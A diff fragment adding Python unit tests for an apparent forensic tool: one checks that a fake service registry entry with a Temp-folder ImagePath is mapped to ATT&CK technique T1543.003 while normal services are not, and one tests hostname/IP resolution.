+                for n, v in (("Dnscache", "C:\\Windows\\system32\\svchost.exe -k NetworkService"),
+                             ("Spooler", "C:\\Windows\\System32\\spoolsv.exe"))]
+        assert "T1543.003" not in {t["id"] for t in map_attack(Evidence(host_name="CLEAN", registry=rows))["techniques"]}
+        rows.append({"hive": "HKLM", "key": "SYSTEM\\CurrentControlSet\\Services\\FakeSvc",
+                     "value_name": "ImagePath", "value_data": "C:\\Windows\\Temp\\f.exe",
+                     "last_write": "", "category": "service"})
+        t = next(t for t in map_attack(Evidence(host_name="DIRTY", registry=rows))["techniques"]
+                 if t["id"] == "T1543.003")
+        assert t["count"] == 1 and "FakeSvc" in t["evidence"][0]
+
+
+class TestResolver:
+    def test_short_hex_like_names_resolve_as_names_not_ips(self):
+        from afa.lateral import Resolver
+        res = Resolver([{"host": "DB02", "ips": ["192.0.2.81"]}, {"host": "dc1.corp.example", "ips": ["192.0.2.82"]}])
+        assert res.name("db02") == "DB02" and res.name("DC1") == "dc1.corp.example"
+        assert res.name("192.0.2.82") == "dc1.corp.example" and res.name("::ffff:192.0.2.81") == "DB02"
+        assert res.name("localhost") is None and res.name("127.0.0.1") is None
